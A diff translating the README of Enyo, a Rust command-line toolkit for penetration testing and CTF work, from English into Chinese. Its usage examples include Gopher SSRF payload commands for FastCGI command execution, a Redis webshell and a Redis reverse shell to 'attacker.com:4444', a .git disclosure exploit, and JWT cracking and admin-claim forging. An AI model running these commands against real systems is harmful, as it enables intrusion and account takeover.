@@ -7,69 +7,74 @@
 <h1 align="center">⚔️ Enyo</h1>
 
 <p align="center">
-  <b>The Cyber Swiss Army Knife for Terminal</b>
+  <b>终端里的网络安全瑞士军刀</b>
 </p>
 
 <p align="center">
-  A powerful command-line toolkit built with Rust, providing various security and encoding utilities for penetration testing, CTF competitions, and daily development tasks.
+  基于 Rust 构建的命令行工具集，提供多种安全与编码工具，适用于渗透测试、CTF 竞赛以及日常开发任务。
 </p>
 
 ---
 
-## ✨ Features
+## ✨ 功能特性
 
-### 🔐 Encoding & Decoding
-| Command | Alias | Description                                           |
-| ------- | ----- | ----------------------------------------------------- |
-| `basex` | `bx`  | Base encoding/decoding (Base16/32/36/58/62/64/91/100) |
-| `basic` | -     | URL encode/decode, Hex, ASCII, XOR, Random string     |
+### 🔐 编码与解码
 
-### 🔒 Cryptography
-| Command   | Alias | Description                                                              |
-| --------- | ----- | ------------------------------------------------------------------------ |
-| `hash`    | -     | Hash functions (MD2/4/5, SHA1/2/3, RIPEMD160, bcrypt, MySQL, NTLM, HMAC) |
-| `hashpow` | `pow` | Hash Proof of Work brute force (MD5/SHA1)                                |
-| `encrypt` | `enc` | File encryption with AES-CTR                                             |
+| 命令    | 别名 | 说明                                           |
+| ------- | ---- | ---------------------------------------------- |
+| `basex` | `bx` | Base 编码/解码（Base16/32/36/58/62/64/91/100） |
+| `basic` | -    | URL 编码/解码、Hex、ASCII、XOR、随机字符串     |
 
-### 🔑 Authentication
-| Command   | Alias | Description                   |
-| --------- | ----- | ----------------------------- |
-| `jwttool` | `jwt` | JWT Print/Crack/Modify/Create |
+### 🔒 密码学
 
-### 🌐 Network & Security
-| Command    | Alias | Description                                        |
-| ---------- | ----- | -------------------------------------------------- |
-| `gopher`   | `gop` | Generate Gopher SSRF payloads (FastCGI/HTTP/Redis) |
-| `githack`  | `gh`  | Git folder disclosure exploit tool                 |
+| 命令      | 别名  | 说明                                                                |
+| --------- | ----- | ------------------------------------------------------------------- |
+| `hash`    | -     | 哈希函数（MD2/4/5、SHA1/2/3、RIPEMD160、bcrypt、MySQL、NTLM、HMAC） |
+| `hashpow` | `pow` | 哈希工作量证明暴力破解（MD5/SHA1）                                  |
+| `encrypt` | `enc` | 使用 AES-CTR 的文件加密                                             |
 
-### 🛠️ Utilities
-| Command      | Alias  | Description                       |
-| ------------ | ------ | --------------------------------- |
-| `timestamp`  | `ts`   | Parse and convert timestamps      |
-| `qrcode`     | `qr`   | QR code generate and parse        |
-| `parser`     | -      | Parse DS_Store, /proc/net files   |
-| `xapple`     | -      | Export files from iOS backups     |
-| `completion` | `comp` | Generate shell completion scripts |
+### 🔑 认证
+
+| 命令      | 别名  | 说明                    |
+| --------- | ----- | ----------------------- |
+| `jwttool` | `jwt` | JWT 打印/破解/修改/创建 |
+
+### 🌐 网络与安全
+
+| 命令      | 别名  | 说明                                        |
+| --------- | ----- | ------------------------------------------- |
+| `gopher`  | `gop` | 生成 Gopher SSRF 载荷（FastCGI/HTTP/Redis） |
+| `githack` | `gh`  | Git 目录泄露利用工具                        |
+
+### 🛠️ 实用工具
+
+| 命令         | 别名   | 说明                          |
+| ------------ | ------ | ----------------------------- |
+| `timestamp`  | `ts`   | 解析与转换时间戳              |
+| `qrcode`     | `qr`   | 二维码生成与解析              |
+| `parser`     | -      | 解析 DS_Store、/proc/net 文件 |
+| `xapple`     | -      | 从 iOS 备份中导出文件         |
+| `completion` | `comp` | 生成 shell 补全脚本           |
 
 ---
 
-## 📦 Installation
+## 📦 安装
 
-### From Source
+### 从源码安装
 
 ```bash
-# Clone the repository
+# 克隆仓库
 git clone https://github.com/virzz/enyo-rs.git
 cd enyo-rs
 
-# Build release version
+# 构建 release 版本
 cargo build --release
 
-# Install to ~/.cargo/bin
+# 安装到 ~/.cargo/bin
 cargo install --path . --bin enyo
 ```
 
-### Via Homebrew (macOS)
+### 通过 Homebrew 安装（macOS）
 
 ```bash
 brew tap virzz/enyo
@@ -78,233 +83,221 @@ brew install enyo
 
 ---
 
-## 🚀 Quick Start
+## 🚀 快速开始
 
-### iOS Backup Export
+### iOS 备份导出
 
 ```bash
-# Find local iOS backups in the system's standard directories
+# 在系统标准目录中查找本地 iOS 备份
 enyo xapple backups
 
-# Inspect a backup using its UUID prefix (info is the default)
+# 使用备份的 UUID 前缀查看信息（info 为默认行为）
 enyo xapple 00008110 info
 enyo xapple 00008110
 
-# List matching files (reads only the decrypted manifest)
+# 列出匹配的文件（仅读取解密后的 manifest）
 enyo xapple 00008110 list --domain HomeDomain --path Library/SMS
 
-# UUID prefixes also work for export
+# UUID 前缀同样适用于导出
 enyo xapple 00008110 -o ./ios-export
 
-# Export to ~/.cache/enyo/xapple/<full-uuid> instead
+# 导出到 ~/.cache/enyo/xapple/<完整-uuid> 而非指定目录
 enyo xapple 00008110 export
 
-# Export an unencrypted Finder/iTunes backup to a new directory
+# 将未加密的 Finder/iTunes 备份导出到新目录
 enyo xapple /path/to/DEVICE_UDID -o ./ios-export
 
-# Encrypted backups prompt for a password without echo when credentials are omitted
+# 加密备份在未提供凭据时会无回显地提示输入密码
 enyo xapple /path/to/DEVICE_UDID -o ./ios-export
 
-# Supply credentials through the environment (or --password) to skip the prompt
+# 通过环境变量（或 --password）提供凭据以跳过提示
 XAPPLE_PASSWORD='backup-password' enyo xapple /path/to/DEVICE_UDID -o ./ios-export
 
-# Export a specific file or directory from one domain
+# 从某个域导出指定文件或目录
 enyo xapple /path/to/DEVICE_UDID -o ./messages \
   --domain HomeDomain --path Library/SMS
 
-# Use a pre-derived hexadecimal key instead of a password
+# 使用预先派生的十六进制密钥替代密码
 XAPPLE_KEY='hex-key' enyo xapple /path/to/DEVICE_UDID -o ./ios-export
 ```
 
-`list` caches only the decrypted manifest; `export` also decrypts the selected
-payload files into `~/.cache/enyo/xapple/<full-uuid>`, creating directories
-automatically. Use `--app` to decrypt/export only `AppDomain*` (including groups
-and plugins), or `--sys` for all other domains. These flags are mutually
-exclusive; omitting both selects all domains. For example:
+`list` 仅缓存解密后的 manifest；`export` 还会将所选载荷文件解密到
+`~/.cache/enyo/xapple/<完整-uuid>`，并自动创建目录。使用 `--app` 仅解密/导出
+`AppDomain*`（包括分组和插件），或使用 `--sys` 处理所有其他域。这两个标志互斥；
+两者都不指定时选择全部域。例如：
 
 ```bash
 enyo xapple 00008110 export --app
 enyo xapple 00008110 list --sys
 ```
 
-The cache includes a plaintext `Manifest.db`, an unencrypted `Manifest.plist`,
-and a `.source` stamp. `Manifest.db` is decrypted straight into the cache, so no
-plaintext backup data is left behind in the system temp directory. The stamp
-records the size and modification time of the
-source `Manifest.plist` and `Manifest.db`, so a newer backup of the same device
-rebuilds the cache instead of reusing stale paths or file contents. Cached
-directories are restricted to the current user (`0700` on Unix).
-Lists are queried from `Manifest.db`; no separate `.list` file is used.
-Cached files use `<first-two-fileID-characters>/<fileID>` to avoid case collisions.
-Directories and symlinks are not exported as entries. `--domain`, `--path`,
-`--app`, and `--sys` limit both what is listed and what is decrypted.
-`export -o` copies selected files into the given directory in
-`domain/relativePath` layout, creating it and its parents when needed. Without
-`-o`, export returns the cache directory.
+缓存包含明文 `Manifest.db`、未加密的 `Manifest.plist` 以及一个 `.source` 标记。
+`Manifest.db` 会直接解密到缓存中，因此系统临时目录不会残留明文备份数据。该标记
+记录了源 `Manifest.plist` 与 `Manifest.db` 的大小和修改时间，因此同一设备更新的
+备份会重建缓存，而不会复用过期路径或文件内容。缓存目录限制为当前用户访问
+（Unix 上为 `0700`）。
+列表从 `Manifest.db` 查询，不使用单独的 `.list` 文件。
+缓存文件使用 `<fileID 前两个字符>/<fileID>` 的路径以避免大小写冲突。
+目录和符号链接不会作为条目导出。`--domain`、`--path`、`--app` 和 `--sys`
+同时限制列出与解密的内容。
+`export -o` 会将所选文件按 `domain/relativePath` 布局复制到指定目录，并在需要时
+创建该目录及其父目录。未指定 `-o` 时，导出返回缓存目录。
 
-Existing atomically published cached files are reused without authentication.
-Manifest sizes can differ from snapshot sizes; decrypted data is retained in full.
-Missing files in the selected scope are decrypted atomically,
-retaining completed files for retries. App and system exports accumulate in the
-same cache. Files already present in an `export -o` directory are left untouched,
-so an interrupted copy can be resumed by running the same command again. Source
-backups are read without modification.
+已原子发布到缓存的现有文件会被复用而无需重新认证。
+Manifest 中的大小可能与快照大小不同；解密后的数据会被完整保留。
+所选范围内缺失的文件会被原子解密，已完成的文件会保留以便重试。App 与系统导出
+会累积在同一缓存中。`export -o` 目录中已存在的文件保持不变，因此中断的复制可以
+通过再次运行相同命令继续。源备份以只读方式访问。
 
-Successfully verified passwords (from the prompt, `--password`, or
-`XAPPLE_PASSWORD`) are saved as plaintext in
-`~/.config/enyo/xapple/.<full-uuid>` (directory mode `0700`, file mode `0600` on
-Unix). Explicit credentials take precedence over the cache. Otherwise the cached
-password is used, and a stale password triggers a new prompt. Credentials are
-ignored for unencrypted backups. Failed passwords and derived keys are never
-saved. Delete the password file to clear it.
+已验证成功的密码（来自提示、`--password` 或 `XAPPLE_PASSWORD`）会以明文形式保存到
+`~/.config/enyo/xapple/.<完整-uuid>`（Unix 上目录模式 `0700`，文件模式 `0600`）。
+显式提供的凭据优先于缓存。否则使用缓存的密码，过期的密码会触发新的提示。
+未加密备份会忽略凭据。失败的密码和派生密钥永不保存。删除密码文件即可清除。
 
-This command uses `crabapple` (GPL-3.0-or-later).
+此命令使用 `crabapple`（GPL-3.0-or-later）。
 
-`xapple backups` checks `~/Library/Application Support/MobileSync/Backup` on
-macOS. On Windows it checks `%USERPROFILE%\Apple\MobileSync\Backup` and
-`%APPDATA%\Apple Computer\MobileSync\Backup`. It lists device names, iOS versions,
-UDIDs, encryption status, and backup paths without asking for a password.
-Systems without a standard iOS backup directory report no backups found.
-UUID prefixes are matched without case sensitivity and must identify one backup;
-ambiguous matches report candidate paths. `info` reads metadata without a password.
-`list` shows file IDs, domains, relative paths, and sizes and supports the same
-domain/path filters and authentication options as export. Full backup paths can
-also be used with `info` and `list`.
-Delete the decrypted backup directory to force decryption again, for example
-after the original backup has changed. Legacy `.list` files are ignored.
+`xapple backups` 在 macOS 上检查 `~/Library/Application Support/MobileSync/Backup`
+目录。在 Windows 上检查 `%USERPROFILE%\Apple\MobileSync\Backup` 和
+`%APPDATA%\Apple Computer\MobileSync\Backup`。它会列出设备名称、iOS 版本、UDID、
+加密状态和备份路径，且不会要求输入密码。没有标准 iOS 备份目录的系统会报告未找到
+备份。UUID 前缀以不区分大小写的方式匹配，且必须唯一确定一个备份；歧义匹配会报告
+候选路径。`info` 无需密码即可读取元数据。`list` 显示文件 ID、域、相对路径和大小，
+并支持与 export 相同的域/路径过滤及认证选项。完整备份路径也可用于 `info` 和 `list`。
+删除已解密的备份目录可强制重新解密，例如在原始备份已经变更之后。旧的 `.list`
+文件会被忽略。
 
-### Base Encoding
+### Base 编码
 
 ```bash
-# Base64 encode
+# Base64 编码
 enyo basex b64e "Hello World"
-# Output: SGVsbG8gV29ybGQ=
+# 输出: SGVsbG8gV29ybGQ=
 
-# Base64 decode
+# Base64 解码
 enyo bx b64d "SGVsbG8gV29ybGQ="
-# Output: Hello World
+# 输出: Hello World
 
-# Auto-detect and decode (fuzzing mode)
+# 自动检测并解码（fuzzing 模式）
 enyo bx "SGVsbG8gV29ybGQ="
 ```
 
-### Hash Calculation
+### 哈希计算
 
 ```bash
-# MD5 hash
+# MD5 哈希
 enyo hash md5 "password"
-# Output: 5f4dcc3b5aa765d61d8327deb882cf99
+# 输出: 5f4dcc3b5aa765d61d8327deb882cf99
 
-# SHA256 hash
+# SHA256 哈希
 enyo hash sha2 -t 256 "password"
 
-# SHA256 with HMAC
+# 使用 HMAC 的 SHA256
 enyo hash sha2 -t 256 -s "secret_key" "message"
 
-# bcrypt generate
+# 生成 bcrypt
 enyo hash bcrypt gen "password"
 
-# MySQL password hash
+# MySQL 密码哈希
 enyo hash mysql5 "password"
 ```
 
-### JWT Tools
+### JWT 工具
 
 ```bash
-# Print JWT content
+# 打印 JWT 内容
 enyo jwt jwtp "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9..."
 
-# Modify JWT claims
+# 修改 JWT claims
 enyo jwt jwtm -t "token" -c "role=admin" -s "secret"
 
-# Crack JWT secret
+# 破解 JWT 密钥
 enyo jwt jwtc -t "token" -m 1 -l 6
 
-# Create new JWT
+# 创建新的 JWT
 enyo jwt jwtg -c "name=test" -c "role=admin" -s "secret"
 ```
 
-### Gopher SSRF Payloads
+### Gopher SSRF 载荷
 
 ```bash
-# FastCGI exploit payload
+# FastCGI 利用载荷
 enyo gopher fastcgi -t "127.0.0.1:9000" -c "id"
 
-# Redis write webshell
+# Redis 写入 webshell
 enyo gopher webshell -t "127.0.0.1:6379" -n "shell.php"
 
-# Redis reverse shell
+# Redis 反弹 shell
 enyo gopher reverse -t "127.0.0.1:6379" -r "attacker.com:4444"
 ```
 
-### Git Hack
+### Git 泄露利用
 
 ```bash
-# Exploit .git folder disclosure
+# 利用 .git 目录泄露
 enyo githack "http://example.com/.git/"
 ```
 
-### Basic Utilities
+### 基础工具
 
 ```bash
-# URL encode
+# URL 编码
 enyo basic urle "hello world"
-# Output: hello%20world
+# 输出: hello%20world
 
-# Hex to string
+# Hex 转字符串
 enyo basic h2s "48656c6c6f"
-# Output: Hello
+# 输出: Hello
 
-# Generate random string
-enyo basic rstr 16 -x  # 16 chars hex string
+# 生成随机字符串
+enyo basic rstr 16 -x  # 16 字符的十六进制字符串
 
-# XOR two strings
+# 对两个字符串进行 XOR
 enyo basic xor "aaaa" "1111"
 ```
 
-### File Encryption
+### 文件加密
 
 ```bash
-# Encrypt file
+# 加密文件
 enyo encrypt -k "12345678901234567890123456789012" file.txt
 
-# Check if file is encrypted
+# 检查文件是否已加密
 enyo encrypt -c file.txt
 ```
 
-### Timestamp
+### 时间戳
 
 ```bash
-# Get current timestamp
+# 获取当前时间戳
 enyo ts
 
-# Parse timestamp to datetime
+# 时间戳转日期时间
 enyo ts 1736441819
-# Output: 2025-01-09 18:30:19
+# 输出: 2025-01-09 18:30:19
 
-# Parse datetime to timestamp
+# 日期时间转时间戳
 enyo ts "2025-01-09 18:30:19"
-# Output: 1736441819
+# 输出: 1736441819
 ```
 
-### QR Code
+### 二维码
 
 ```bash
-# Generate QR code to terminal
+# 在终端生成二维码
 enyo qr qrgen "https://example.com"
 
-# Generate QR code to file
+# 生成二维码到文件
 enyo qr qrgen -o qrcode.png "https://example.com"
 
-# Binary string to QR code
+# 二进制字符串转二维码
 enyo qr qrbs "100110101001..."
 ```
 
 ---
 
-## 🔧 Shell Completion
+## 🔧 Shell 补全
 
-Generate shell completion scripts:
+生成 shell 补全脚本：
 
 ```bash
 # Bash
@@ -322,48 +315,48 @@ enyo completion powershell > enyo.ps1
 
 ---
 
-## 📖 Workspace Crates
+## 📖 工作区 Crates
 
-The CLI and command modules are organized as a Cargo workspace:
+CLI 与各命令模块组织为一个 Cargo 工作区：
 
 ```bash
-# Build the main CLI
+# 构建主 CLI
 cargo build --release
 
-# Test all workspace members
+# 测试所有工作区成员
 cargo test --workspace
 ```
 
-- `src`: source directory for the root `enyo` package
-- `crates/core`: shared input/output and action traits
-- `crates/*`: one library crate per command module
+- `src`：根 `enyo` 包的源码目录
+- `crates/core`：共享的输入/输出与 action trait
+- `crates/*`：每个命令模块对应一个库 crate
 
 ---
 
-## 🧪 Development
+## 🧪 开发
 
 ```bash
-# Run tests
+# 运行测试
 cargo test
 
-# Run clippy
+# 运行 clippy
 cargo clippy
 
-# Format code
+# 格式化代码
 cargo fmt
 
-# Build documentation
+# 构建文档
 cargo doc --open
 ```
 
 ---
 
-## 📜 License
+## 📜 许可证
 
-This project is licensed under the MIT License - see the [LICENSE](LICENSE) file for details.
+本项目基于 MIT 许可证发布，详见 [LICENSE](LICENSE) 文件。
 
 ---
 
 <p align="center">
-  <i>Named after Enyo (Ἐνυώ) - the Greek goddess of war and destruction</i>
+  <i>名称源自 Enyo（Ἐνυώ）——希腊战争与毁灭女神</i>
 </p>
